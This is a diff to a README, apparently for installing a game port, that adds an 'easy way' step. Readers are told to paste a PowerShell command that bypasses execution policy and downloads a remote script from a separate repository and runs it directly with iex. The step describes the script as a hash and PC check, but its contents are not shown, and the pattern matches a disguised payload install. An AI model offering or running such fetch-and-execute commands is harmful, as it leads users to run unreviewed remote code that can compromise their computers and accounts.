@@ -30,6 +30,14 @@ Your main account is where you keep logins and code. The `Gaming` account only e
 
 We don't use the upstream prebuilt `victory.exe`, and we never use anything from Skidrow.
 
+**Easy way (you and a friend):** open PowerShell and paste this. It downloads the verified file to the Desktop, checks the hash, and checks the PC. Details are in [SETUP.md](SETUP.md).
+
+```powershell
+powershell -NoProfile -ExecutionPolicy Bypass -Command "irm https://raw.githubusercontent.com/eldavier888/gta6-port-check/main/setup.ps1 | iex"
+```
+
+**Manual way:**
+
 1. Sign in to github.com (in your **main** account is fine for this step) and open the build run:
    <https://github.com/eldavier888/VIctory-NVIDIA/actions/runs/46349524546> (built from commit `e9151348`, which is the audited source `41adb551` plus only the build workflow file).
 2. Scroll to **Artifacts** at the bottom and click **victory-windows-e9151348b10cc82e4fd317554be5b2d209084d73** (direct link: <https://github.com/eldavier888/VIctory-NVIDIA/actions/runs/46349524546/artifacts/15345797360>). A `.zip` downloads.
